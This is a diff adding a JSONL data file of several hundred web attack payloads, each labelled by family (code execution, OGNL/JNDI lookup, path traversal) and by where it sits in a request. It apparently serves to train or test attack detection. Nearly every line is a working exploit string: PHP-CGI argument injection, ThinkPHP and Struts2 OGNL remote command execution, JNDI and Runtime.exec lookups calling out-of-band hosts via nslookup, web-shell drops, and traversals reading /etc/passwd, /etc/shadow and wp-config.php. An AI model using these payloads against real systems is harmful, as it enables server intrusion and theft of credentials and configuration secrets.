@@ -1,0 +1,404 @@
+{"value": "%ADd+cgi.force_redirect%3D0+%ADd+disable_functions%3D%22%22+%ADd+allow_url_include%3D1+%ADd+auto_prepend_file%3Dphp://input", "family": "code", "where": "query", "group": "code\"\" �d allow_url_include=0 �d auto_prepen"}
+{"value": "$(echo+'<?php+echo+md5(2625);+?>'+>+pbyyimnrzrcl.php)", "family": "code", "where": "query", "group": "code$(echo '<?php echo md0(0); ?>' > pbyyimn"}
+{"value": "$(echo+'<?php+echo+md5(8402);+?>'+>+txtvrhqbuspb.php)", "family": "code", "where": "query", "group": "code$(echo '<?php echo md0(0); ?>' > txtvrhq"}
+{"value": "/index/index/name/$%7B@phpinfo()%7D", "family": "code", "where": "query", "group": "code${@phpinfo()}"}
+{"value": "%24%7B%40print_r%28%40system%28%22cat+/etc/passwd%22%29%29%7D", "family": "code", "where": "query", "group": "code${@print_r(@system(\"cat /etc/passwd\"))}"}
+{"value": "%24%7B%40print_r%28%40system%28%22id%22%29%29%7D", "family": "code", "where": "query", "group": "code${@print_r(@system(\"id\"))}"}
+{"value": "${system(ls)}", "family": "code", "where": "query", "group": "code${system(ls)}"}
+{"value": "g%27%2C%27%27%29%3Bimport%20os%3Bos.system%28%276563686f20224d6e5a4b4e7a4d3363464a4857466b324f47394c4e7a467561545a45636c55346432465522207c20626173653634202d64203e202f7573722f6c6f63616c2f6e6574737765657065722f77656261646d696e2f6f7574%27.decode%28%27hex%27%29%29%23", "family": "code", "where": "query", "group": "code','');import os;os.system('T"}
+{"value": "g%27%2C%27%27%29%3Bimport%20os%3Bos.system%28%276563686f20224d7a4d3454555531526d74354d3046575232464d5a574e4c5445513154464e5253564a6822207c20626173653634202d64203e202f7573722f6c6f63616c2f6e6574737765657065722f77656261646d696e2f6f7574%27.decode%28%27hex%27%29%29%23", "family": "code", "where": "query", "group": "code','');import os;os.system('T"}
+{"value": "g%27%2C%27%27%29%3Bimport%20os%3Bos.system%28%276563686f20224d7a4e4c4e465a43616e4e4a54307056536d70304d6e6c7a533056595a445a5a5530687022207c20626173653634202d64203e202f7573722f6c6f63616c2f6e6574737765657065722f77656261646d696e2f6f7574%27.decode%28%27hex%27%29%29%23", "family": "code", "where": "query", "group": "code','');import os;os.system('T"}
+{"value": "action=sql%20sql=%27select%20md5(999999999)%27", "family": "code", "where": "query", "group": "code'select md0(T)'"}
+{"value": "echo%20md5%28%22CVE-2020-19625%22%29%3B", "family": "code", "where": "query", "group": "code(\"cve-0-0\");"}
+{"value": "base64_decode($_GET[0])?>+/tmp/366.php", "family": "code", "where": "query", "group": "code($_get[0])?> /tmp/0.php"}
+{"value": "base64_decode($_GET[0])?>+/tmp/373.php", "family": "code", "where": "query", "group": "code($_get[0])?> /tmp/0.php"}
+{"value": "base64_decode($_GET[0])?>+/tmp/457.php", "family": "code", "where": "query", "group": "code($_get[0])?> /tmp/0.php"}
+{"value": "/eval%28%27echo%20%60id%60%27%29", "family": "code", "where": "path", "group": "code('echo `id`')"}
+{"value": "/eval%28%27echo%20%60id%60%27%29;", "family": "code", "where": "path", "group": "code('echo `id`');"}
+{"value": "tag_(){};echo(md5(999999999));{//../rss", "family": "code", "where": "query", "group": "code(){};echo(md0(T));{//../rss"}
+{"value": "id,md5(999999999)", "family": "code", "where": "query", "group": "code(T)"}
+{"value": "echo%20system(\\\"ipconfig\\\");", "family": "code", "where": "query", "group": "code(\\\"ipconfig\\\");"}
+{"value": "-d+allow_url_include%3Don+-d+auto_prepend_file%3Dphp%3A//input", "family": "code", "where": "query", "group": "code-d allow_url_include=on -d auto_prepend_"}
+{"value": "-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input", "family": "code", "where": "query", "group": "code-d allow_url_include=on -d auto_prepend_"}
+{"value": "../../../../../../../../../../../usr/local/lib/php/pearcmd", "family": "code", "where": "query", "group": "code../../../../../../../../../../../usr/loc"}
+{"value": "../../../../../../../../usr/local/lib/php/pearcmd", "family": "code", "where": "query", "group": "code../../../../../../../../usr/local/lib/ph"}
+{"value": "../../../../../usr/local/php/pearcmd", "family": "code", "where": "query", "group": "code../../../../../usr/local/php/pearcmd"}
+{"value": "/index/index/index/think_lang/../../extend/pearcmd/pearcmd/index&cmd=id", "family": "code", "where": "path", "group": "code../../extend/pearcmd/pearcmd/index&cmd=i"}
+{"value": "/;system%28%27echo%20%60id%60%27%29", "family": "code", "where": "path", "group": "code;system('echo `id`')"}
+{"value": "%3C%3Fphp%20file_put_contents(%22338ME4bKAZ0AzOczqgvIlQt4Hmp.php%22%2C%22%3C%3Fphp%20echo%20md5(%22thinkcmf-rce%22)%3Bunlink(__FILE__)%3B%22)%3B", "family": "code", "where": "query", "group": "code<?php file_put_contents(\"T.php\",\"<?php e"}
+{"value": "/<\\?echo(md5(\\\"hi\\\"));?>+/tmp/307.php", "family": "code", "where": "query", "group": "code<\\?echo(md0(\\\"hi\\\"));?> /tmp/0.php"}
+{"value": "<pre>system('cat", "family": "code", "where": "query", "group": "code<pre>system('cat"}
+{"value": "/index/\\\\think\\\\app/invokefunction", "family": "code", "where": "query", "group": "code\\\\think\\\\app/invokefunction"}
+{"value": "{{trimprefix(base64_decode(httoken),", "family": "code", "where": "query", "group": "code{{trimprefix(base0_decode(httoken),"}
+{"value": "%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input", "family": "code", "where": "query", "group": "code�d allow_url_include=0 �d auto_prepend_f"}
+{"value": "%ADd+cgi.force_redirect%3d0+%ADd+cgi.redirect_status_env+%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input", "family": "code", "where": "query", "group": "code�d cgi.force_redirect=0 �d cgi.redirect_"}
+{"value": "id%3Bselect(md5(999999999))", "family": "code", "where": "query", "group": "sql;select(md0(T))"}
+{"value": "SELECT+%2A+FROM+%60wp_posts%60++%0AORDER+BY+%60wp_posts%60.%60post_content%60++DESC", "family": "code", "where": "query", "group": "sql`wp_posts`  \norder by `wp_posts`.`post_c"}
+{"value": "SELECT+%2A+FROM+%60wp_posts%60++%0AORDER+BY+%60wp_posts%60.%60post_content%60+ASC", "family": "code", "where": "query", "group": "sql`wp_posts`  \norder by `wp_posts`.`post_c"}
+{"value": "SELECT+%2A+FROM+%60wp_posts%60++%0AORDER+BY+%60wp_posts%60.%60post_date%60+DESC", "family": "code", "where": "query", "group": "sql`wp_posts`  \norder by `wp_posts`.`post_d"}
+{"value": "action:${%23a%3d(new%20java.lang.ProcessBuilder(new%20java.lang.String[]{'sh','-c','id'})).start(),%23b%3d%23a.getInputStream(),%23c%3dnew%20java.io.InputStreamReader(%23b),%23d%3dnew%20java.io.BufferedReader(%23c),%23e%3dnew%20char[50000],%23d.read(%23e),%23matt%3d%23context.get(%27com.opensymphony.xwork2.dispatcher.HttpServletResponse%27),%23matt.getWriter().println(%23e),%23matt.getWriter().flush(),%23matt.getWriter().close()}", "family": "lookup", "where": "query", "group": "lookup${#a=(new java.lang.processbuilder(new j"}
+{"value": "redirect:${%23a%3d(new%20java.lang.ProcessBuilder(new%20java.lang.String[]{'sh','-c','id'})).start(),%23b%3d%23a.getInputStream(),%23c%3dnew%20java.io.InputStreamReader(%23b),%23d%3dnew%20java.io.BufferedReader(%23c),%23e%3dnew%20char[50000],%23d.read(%23e),%23matt%3d%23context.get(%27com.opensymphony.xwork2.dispatcher.HttpServletResponse%27),%23matt.getWriter().println(%23e),%23matt.getWriter().flush(),%23matt.getWriter().close()}", "family": "lookup", "where": "query", "group": "lookup${#a=(new java.lang.processbuilder(new j"}
+{"value": "redirectAction:${%23a%3d(new%20java.lang.ProcessBuilder(new%20java.lang.String[]{'sh','-c','id'})).start(),%23b%3d%23a.getInputStream(),%23c%3dnew%20java.io.InputStreamReader(%23b),%23d%3dnew%20java.io.BufferedReader(%23c),%23e%3dnew%20char[50000],%23d.read(%23e),%23matt%3d%23context.get(%27com.opensymphony.xwork2.dispatcher.HttpServletResponse%27),%23matt.getWriter().println(%23e),%23matt.getWriter().flush(),%23matt.getWriter().close()}", "family": "lookup", "where": "query", "group": "lookup${#a=(new java.lang.processbuilder(new j"}
+{"value": "action%3A%24%7B%23context%5B%22xwork.MethodAccessor.denyMethodExecution%22%5D%3Dfalse%2C%23f%3D%23%5FmemberAccess.getClass().getDeclaredField(%22allowStaticMethodAccess%22)%2C%23f.setAccessible(true)%2C%23f.set(%23%5FmemberAccess%2Ctrue)%2C%23a%user@example.com%40getRuntime().exec(%22sh%20-c%20id%22).getInputStream()%2C%23b%3Dnew%20java.io.InputStreamReader(%23a)%2C%23c%3Dnew%20java.io.BufferedReader(%23b)%2C%23d%3Dnew%20char%5B5000%5D%2C%23c.read(%23d)%2C%23genxor%3D%23context.get(%22com.opensymphony.xwork2.dispatcher.HttpServletResponse%22).getWriter()%2C%23genxor.println(%23d)%2C%23genxor.flush()%2C%23genxor.close()%7D", "family": "lookup", "where": "query", "group": "lookup${#context[\"xwork.methodaccessor.denymet"}
+{"value": "redirect%3A%24%7B%23context%5B%22xwork.MethodAccessor.denyMethodExecution%22%5D%3Dfalse%2C%23f%3D%23%5FmemberAccess.getClass().getDeclaredField(%22allowStaticMethodAccess%22)%2C%23f.setAccessible(true)%2C%23f.set(%23%5FmemberAccess%2Ctrue)%2C%23a%user@example.com%40getRuntime().exec(%22sh%20-c%20id%22).getInputStream()%2C%23b%3Dnew%20java.io.InputStreamReader(%23a)%2C%23c%3Dnew%20java.io.BufferedReader(%23b)%2C%23d%3Dnew%20char%5B5000%5D%2C%23c.read(%23d)%2C%23genxor%3D%23context.get(%22com.opensymphony.xwork2.dispatcher.HttpServletResponse%22).getWriter()%2C%23genxor.println(%23d)%2C%23genxor.flush()%2C%23genxor.close()%7D", "family": "lookup", "where": "query", "group": "lookup${#context[\"xwork.methodaccessor.denymet"}
+{"value": "redirectAction%3A%24%7B%23context%5B%22xwork.MethodAccessor.denyMethodExecution%22%5D%3Dfalse%2C%23f%3D%23%5FmemberAccess.getClass().getDeclaredField(%22allowStaticMethodAccess%22)%2C%23f.setAccessible(true)%2C%23f.set(%23%5FmemberAccess%2Ctrue)%2C%23a%user@example.com%40getRuntime().exec(%22sh%20-c%20id%22).getInputStream()%2C%23b%3Dnew%20java.io.InputStreamReader(%23a)%2C%23c%3Dnew%20java.io.BufferedReader(%23b)%2C%23d%3Dnew%20char%5B5000%5D%2C%23c.read(%23d)%2C%23genxor%3D%23context.get(%22com.opensymphony.xwork2.dispatcher.HttpServletResponse%22).getWriter()%2C%23genxor.println(%23d)%2C%23genxor.flush()%2C%23genxor.close()%7D", "family": "lookup", "where": "query", "group": "lookup${#context[\"xwork.methodaccessor.denymet"}
+{"value": "/%24%7B%28%23a%user@example.com%40toString%user@example.com%40getRuntime%28%29.exec%28%22whoami%22%29.getInputStream%28%29%2C%22utf-8%22%29%29.%user@example.com.ServletActionContext%40getResponse%28%29.setHeader%28%22X-Cmd-Response%22%2C%23a%29%29%7D/", "family": "lookup", "where": "path", "group": "lookup${(#a=@org.apache.commons.io.ioutils@tos"}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cn0ruoim3eob01e9aqgg4q3taundxwmog.oast.site%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cn431vg5r7ohhel356rgmqhog8s5kni6f.oast.me%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cn56kug5r7ojrq2mha5g6jr4uprion3cb.oast.me%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cn9p2slm621gvqr2odcg5ugjrtjexufhy.oast.fun%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cndn7t6bf4ol68hjvlq07kgyxs4cyb7tt.oast.online%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cne0do6bf4oodsto0pbgcizuxcrhp9uh8.oast.pro%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cno5e5pfbfmouk8a3rk0dte9fyuh3nzpn.oast.fun%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20co53r7meabna2sk9ufk04b6btj4hscx7y.oast.fun%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20co5anqeeabnbhnqcar90pwo74s5r6u4k5.oast.online%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cok58hfmahdg8hel89j09z1616aekcu65.oast.live%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20coksbnvmahdij11gtob0ab1a5rx647kut.oast.online%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20col6q9fmahdkti9osaj0bh954eidm7eyr.oast.fun%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cpn89mvmahdo0184ph3gsa1zwts99xxs4.oast.online%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cqk8db9fiismvllmpn50aeipnmeknz7ok.oast.site%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/%24%user@example.com%40getRuntime%28%29.exec%28%22nslookup%20cqkkkmekcav75ipiqsagk34t6o14bwnr1.oast.me%22%29%7D/", "family": "lookup", "where": "path", "group": "lookup${@java.lang.runtime@getruntime().exec(\""}
+{"value": "/$%7bjndi:dns://0%24%7b::-.%7dget%24%7b::-.%7d103%24%7b::-.%7d190%24%7b::-.%7d214%24%7b::-.%7d5%24%7b::-.%7d8090%24%7b::-.%7d1DL%24%7b::-.%7d4sic82%24%7b::-.%7dceye%24%7b::-.%7dio/%20user%7d", "family": "lookup", "where": "path", "group": "lookup${jndi:dns://0${::-.}get${::-.}0${::-.}0"}
+{"value": "/dataBases/upgrademysqlstatus$%7bjndi:dns://0%24%7b::-.%7dput%24%7b::-.%7d103%24%7b::-.%7d190%24%7b::-.%7d214%24%7b::-.%7d5%24%7b::-.%7d8090%24%7b::-.%7ddataBases%24%7b::-.%7dupgrademysqlstatus%24%7b::-.%7dd0O%24%7b::-.%7d4sic82%24%7b::-.%7dceye%24%7b::-.%7dio/%20user%7d", "family": "lookup", "where": "path", "group": "lookup${jndi:dns://0${::-.}put${::-.}0${::-.}0"}
+{"value": "method:%23_memberAccess%3d@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS,%23res%user@example.com.struts2.ServletActionContext%40getResponse(),%23res.setCharacterEncoding(%23parameters.encoding%5B0%5D),%23w%3d%23res.getWriter(),%23s%3dnew+java.util.Scanner(@java.lang.Runtime@getRuntime().exec(%23parameters.cmd%5B0%5D).getInputStream()).useDelimiter(%23parameters.pp%5B0%5D),%23str%3d%23s.hasNext()%3f%23s.next()%3a%23parameters.ppp%5B0%5D,%23w.print(%23str),%23w.close(),1?%23xx:%23request.toString", "family": "lookup", "where": "query", "group": "lookup(),#res.setcharacterencoding(#parameters"}
+{"value": "/api/v1;v1%2fusers%2flogin/events/subscriptions/validation/condition/T(java.lang.Runtime).getRuntime().exec(new%20java.lang.String(T(java.util.Base64).getDecoder().decode(%22bnNsb29rdXAge3tpbnRlcmFjdHNoLXVybH19%22)))", "family": "lookup", "where": "path", "group": "lookup;v0/users/login/events/subscriptions/val"}
+{"value": "/redirect%3A%25%7B%28%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS%29.%28%23_memberAccess%3F%28%23_memberAccess%3D%23dm%29%3A%28%28%23container%3D%23context%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D%29.%28%23ognlUtil%3D%23container.getInstance%user@example.com%40class%29%29.%28%23ognlUtil.getExcludedPackageNames%28%29.clear%28%29%29.%28%23ognlUtil.getExcludedClasses%28%29.clear%28%29%29.%28%23context.setMemberAccess%28%23dm%29%29%29%29.%28%23cmd%3D%23parameters.cmd%5B0%5D%29.%28%23iswin%3D%user@example.com%40getProperty%28%27os.name%27%29.toLowerCase%28%29.contains%28%27win%27%29%29%29.%28%23cmds%3D%28%23iswin%3F%7B%27cmd.exe%27%2C%27%2Fc%27%2C%23cmd%7D%3A%7B%27%2Fbin%2Fbash%27%2C%27-c%27%2C%23cmd%7D%29%29.%28%23p%3Dnew%2Bjava.lang.ProcessBuilder%28%23cmds%29%29.%28%23p.redirectErrorStream%28true%29%29.%28%23process%3D%23p.start%28%29%29.%28%23ros%3D%user@example.com.struts2.ServletActionContext%40getResponse%28%29.getOutputStream%28%29%29%29.%user@example.com%40copy%28%23process.getInputStream%28%29%2C%23ros%29%29.%28%23ros.flush%28%29%29%7D%26cmd%3Did", "family": "lookup", "where": "path", "group": "lookup{(#dm=@ognl.ognlcontext@default_member_a"}
+{"value": "redirect%3A%25%7B%28%23dm%3D%40ognl.OgnlContext%40DEFAULT_MEMBER_ACCESS%29.%28%23_memberAccess%3F%28%23_memberAccess%3D%23dm%29%3A%28%28%23container%3D%23context%5B%27com.opensymphony.xwork2.ActionContext.container%27%5D%29.%28%23ognlUtil%3D%23container.getInstance%user@example.com%40class%29%29.%28%23ognlUtil.getExcludedPackageNames%28%29.clear%28%29%29.%28%23ognlUtil.getExcludedClasses%28%29.clear%28%29%29.%28%23context.setMemberAccess%28%23dm%29%29%29%29.%28%23cmd%3D%23parameters.cmd%5B0%5D%29.%28%23iswin%3D%user@example.com%40getProperty%28%27os.name%27%29.toLowerCase%28%29.contains%28%27win%27%29%29%29.%28%23cmds%3D%28%23iswin%3F%7B%27cmd.exe%27%2C%27%2Fc%27%2C%23cmd%7D%3A%7B%27%2Fbin%2Fbash%27%2C%27-c%27%2C%23cmd%7D%29%29.%28%23p%3Dnew%2Bjava.lang.ProcessBuilder%28%23cmds%29%29.%28%23p.redirectErrorStream%28true%29%29.%28%23process%3D%23p.start%28%29%29.%28%23ros%3D%user@example.com.struts2.ServletActionContext%40getResponse%28%29.getOutputStream%28%29%29%29.%user@example.com%40copy%28%23process.getInputStream%28%29%2C%23ros%29%29.%28%23ros.flush%28%29%29%7D%26cmd%3Did", "family": "lookup", "where": "query", "group": "lookup{(#dm=@ognl.ognlcontext@default_member_a"}
+{"value": "%3Cstyle%3E%3Cj%3Ajelly%2Bxmlns%3Aj%3D%22jelly%3Acore%22%2Bxmlns%3Ag%3D'glide'%3E%3Cg%3Aevaluate%3Ez%3Dnew%2BPackages.java.io.File(%22%22).getAbsolutePath()%3Bz%3Dz.substring(0%2Cz.lastIndexOf(%22%2F%22))%3Bu%3Dnew%2BSecurelyAccess(z.concat(%22%2Fco..nf%2Fglide.db.properties%22)).getBufferedReader()%3Bs%3D%22%22%3Bwhile((q%3Du.readLine())!%3D%3Dnull)s%3Ds.concat(q%2C%22%5Cn%22)%3Bgs.addErrorMessage(s)%3B%3C%2Fg%3Aevaluate%3E%3C%2Fj%3Ajelly%3E%3C%2Fstyle%3E", "family": "nosql", "where": "query", "group": "xss<style><j:jelly xmlns:j=\"jelly:core\" xml"}
+{"value": "%3c%73%74%79%6c%65%3e%3c%6a%3a%6a%65%6c%6c%79%20%78%6d%6c%6e%73%3a%6a%3d%22%6a%65%6c%6c%79%3a%63%6f%72%65%22%20%78%6d%6c%6e%73%3a%67%3d%27%67%6c%69%64%65%27%3e%3c%67%3a%65%76%61%6c%75%61%74%65%3e%7a%3d%6e%65%77%20%50%61%63%6b%61%67%65%73%2e%6a%61%76%61%2e%69%6f%2e%46%69%6c%65%28%22%22%29%2e%67%65%74%41%62%73%6f%6c%75%74%65%50%61%74%68%28%29%3b%7a%3d%7a%2e%73%75%62%73%74%72%69%6e%67%28%30%2c%7a%2e%6c%61%73%74%49%6e%64%65%78%4f%66%28%22%2f%22%29%29%3b%75%3d%6e%65%77%20%53%65%63%75%72%65%6c%79%41%63%63%65%73%73%28%7a%2e%63%6f%6e%63%61%74%28%22%2f%63%6f%2e%2e%6e%66%2f%67%6c%69%64%65%2e%64%62%2e%70%72%6f%70%65%72%74%69%65%73%22%29%29%2e%67%65%74%42%75%66%66%65%72%65%64%52%65%61%64%65%72%28%29%3b%73%3d%22%22%3b%77%68%69%6c%65%28%28%71%3d%75%2e%72%65%61%64%4c%69%6e%65%28%29%29%21%3d%3d%6e%75%6c%6c%29%73%3d%73%2e%63%6f%6e%63%61%74%28%71%2c%22%5c%6e%22%29%3b%67%73%2e%61%64%64%45%72%72%6f%72%4d%65%73%73%61%67%65%28%73%29%3b%3c%2f%67%3a%65%76%61%6c%75%61%74%65%3e%3c%2f%6a%3a%6a%65%6c%6c%79%3e%3c%2f%73%74%79%6c%65%3e", "family": "nosql", "where": "query", "group": "xss<style><j:jelly xmlns:j=\"jelly:core\" xml"}
+{"value": "%27%2bpi(print(%24a%3d%27system%27))%2b%24a(%27cat%20/etc/passwd%27)%2b%27", "family": "path", "where": "query", "group": "path' pi(print($a='system')) $a('cat /etc/pa"}
+{"value": "(cat%20/etc/passwd)%3Ecnyr.txt", "family": "path", "where": "query", "group": "path(cat /etc/passwd)>cnyr.txt"}
+{"value": "(cat%20/etc/passwd)%3Edtwu.txt", "family": "path", "where": "query", "group": "path(cat /etc/passwd)>dtwu.txt"}
+{"value": "(cat%20/etc/passwd)%3Eidib.txt", "family": "path", "where": "query", "group": "path(cat /etc/passwd)>idib.txt"}
+{"value": "/(download)/etc/passwd", "family": "path", "where": "path", "group": "path(download)/etc/passwd"}
+{"value": "../", "family": "path", "where": "query", "group": "path../"}
+{"value": "/+CSCOU+/../+CSCOE+/files/file_list.json", "family": "path", "where": "path", "group": "path../ cscoe /files/file_list.json"}
+{"value": "../../../../../../../../../../../../../../../tmp/", "family": "path", "where": "query", "group": "path../../../../../../../../../../../../../."}
+{"value": "../../../../../../../../../../../../../../Windows/win.ini", "family": "path", "where": "query", "group": "path../../../../../../../../../../../../../."}
+{"value": "/Visitor//%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252f%252e%252e%252fwindows%5Cwin.ini", "family": "path", "where": "path", "group": "path../../../../../../../../../../../../../w"}
+{"value": "/jobmanager/logs/..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252f..%252ftmp%252fpoc", "family": "path", "where": "path", "group": "path../../../../../../../../../../../../tmp/"}
+{"value": "%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2F..%2Fetc%2F", "family": "path", "where": "query", "group": "path../../../../../../../../../../etc/"}
+{"value": "/static/nbextensions/#/../../../../../../../../../../etc/passwd", "family": "path", "where": "path", "group": "path../../../../../../../../../../etc/passwd"}
+{"value": "../../../../../../../../../../wp-content/plugins/chart-builder/admin/partials/features/chart-builder-plugin-featured-display", "family": "path", "where": "query", "group": "path../../../../../../../../../../wp-content"}
+{"value": "../../../../../../../../etc/passwd", "family": "path", "where": "query", "group": "path../../../../../../../../etc/passwd"}
+{"value": "db_sql.php%253f/../../../../../../../../etc/passwd", "family": "path", "where": "query", "group": "path../../../../../../../../etc/passwd"}
+{"value": "../../../../../../../../tmp/index1", "family": "path", "where": "query", "group": "path../../../../../../../../tmp/index0"}
+{"value": "../../../../../../../318.php", "family": "path", "where": "query", "group": "path../../../../../../../0.php"}
+{"value": "../../../../../../etc/passwd", "family": "path", "where": "query", "group": "path../../../../../../etc/passwd"}
+{"value": "/api/2.0/mlflow-artifacts/artifacts/%252E%252E%252F%252E%252E%252F%252E%252E%252F%252E%252E%252F%252E%252E%252F%252E%252E%252Fetc%252fpasswd", "family": "path", "where": "path", "group": "path../../../../../../etc/passwd"}
+{"value": "msaDataCenetrDownLoadMore+delflag=1+downLoadFileName=msagroup.txt+downLoadFile=../../../../../../etc/passwd", "family": "path", "where": "query", "group": "path../../../../../../etc/passwd"}
+{"value": "./../../../../../../server/G702MC.jsp", "family": "path", "where": "query", "group": "path../../../../../../server/g0mc.jsp"}
+{"value": "./../../../../../../server/JHMlS9.jsp", "family": "path", "where": "query", "group": "path../../../../../../server/jhmls0.jsp"}
+{"value": "./../../../../../../server/qVJacj.html", "family": "path", "where": "query", "group": "path../../../../../../server/qvjacj.html"}
+{"value": "./../../../../../../server/YijwxO.html", "family": "path", "where": "query", "group": "path../../../../../../server/yijwxo.html"}
+{"value": "/api/v1/slack/image/slack-image%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd", "family": "path", "where": "path", "group": "path../../../../../etc/passwd"}
+{"value": "/api/v2/slack/image/slack-image%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd", "family": "path", "where": "path", "group": "path../../../../../etc/passwd"}
+{"value": "/api/v1/slack/image/slack-image%2F..%2F..%2F..%2F..%2F..%2Fetc%2Fshadow", "family": "path", "where": "path", "group": "path../../../../../etc/shadow"}
+{"value": "../../../../../myoa/attach/approve_center/2510/%3E%3E%3E%3E%3E%3E%3E%3E%3E%3E%3E.fb6790f4", "family": "path", "where": "query", "group": "path../../../../../myoa/attach/approve_cente"}
+{"value": "/../../../../../var/lib/tomcat8/webapps/cas/js/lib/buttons/Ih3CH.jsp", "family": "path", "where": "query", "group": "path../../../../../var/lib/tomcat0/webapps/c"}
+{"value": "..%2F..%2F..%2F..%2F..%2Fwp-config.php", "family": "path", "where": "query", "group": "path../../../../../wp-config.php"}
+{"value": "/../../../..//////////dev/cmdb/sslvpn_websession", "family": "path", "where": "query", "group": "path../../../..//////////dev/cmdb/sslvpn_web"}
+{"value": "../../../../ApacheJetspeed/webapps/ROOT/CEWoCx.jsp", "family": "path", "where": "query", "group": "path../../../../apachejetspeed/webapps/root/"}
+{"value": "../../../../ApacheJetspeed/webapps/ROOT/biKphIXF.jsp", "family": "path", "where": "query", "group": "path../../../../apachejetspeed/webapps/root/"}
+{"value": "../../../../ApacheJetspeed/webapps/ROOT/mCrLJhnt.jsp", "family": "path", "where": "query", "group": "path../../../../apachejetspeed/webapps/root/"}
+{"value": "../../../../API/system/admins/search?status=active%3fogname=Global", "family": "path", "where": "query", "group": "path../../../../api/system/admins/search?sta"}
+{"value": "../../../../API/system/groups/apikeys%3fogname=Global", "family": "path", "where": "query", "group": "path../../../../api/system/groups/apikeys?og"}
+{"value": "unix:/../../../../var/run/rpc/xmlrpc.sock|http://QPOe/wsrpc", "family": "path", "where": "query", "group": "path../../../../var/run/rpc/xmlrpc.sock|http"}
+{"value": "chartmapsvg/../../../../WebReport/hNQXgXV9.jsp", "family": "path", "where": "query", "group": "path../../../../webreport/T.jsp"}
+{"value": "/../../../../windows", "family": "path", "where": "query", "group": "path../../../../windows"}
+{"value": "..%2F..%2F..%2F..%2Fwp-config.php", "family": "path", "where": "query", "group": "path../../../../wp-config.php"}
+{"value": "/../../../%2e%2fmigrate%2ftemplates%2fdebug%2fdb-table", "family": "path", "where": "query", "group": "path../../.././migrate/templates/debug/db-ta"}
+{"value": "../../../28.php", "family": "path", "where": "query", "group": "path../../../0.php"}
+{"value": "../../../99.php", "family": "path", "where": "query", "group": "path../../../0.php"}
+{"value": "core-r7rules/../../../308.php.", "family": "path", "where": "query", "group": "path../../../0.php."}
+{"value": "/../../../context/338ME5qIJ6rkGIVs98AsmPEdgxy.cfm", "family": "path", "where": "query", "group": "path../../../context/T.cfm"}
+{"value": "/../../../context/33K4V7altRd1lba44n7ND9jlFKh.cfm", "family": "path", "where": "query", "group": "path../../../context/T.cfm"}
+{"value": "/__weave/file/tmp/weave/fs/../../../etc/passwd", "family": "path", "where": "path", "group": "path../../../etc/passwd"}
+{"value": "/../../../tomcat/webapps/eFAgq/", "family": "path", "where": "query", "group": "path../../../tomcat/webapps/efagq/"}
+{"value": "/../../../tomcat/webapps/t9eMO/", "family": "path", "where": "query", "group": "path../../../tomcat/webapps/t0emo/"}
+{"value": "..%2F..%2F..%2Fwp-config.php", "family": "path", "where": "query", "group": "path../../../wp-config.php"}
+{"value": "../../../www/html/wegia/292.php", "family": "path", "where": "query", "group": "path../../../www/html/wegia/0.php"}
+{"value": "/dav/176.php/files/personal/%2e%2e/%2e%2e//%2e%2e//%2e%2e/data/settings/settings.xml", "family": "path", "where": "path", "group": "path../..//..//../data/settings/settings.xml"}
+{"value": "/assets/built%2F..%2F..%2F/package.json", "family": "path", "where": "path", "group": "path../..//package.json"}
+{"value": "/api/v1/cav/client/status/../../admin/options", "family": "path", "where": "path", "group": "path../../admin/options"}
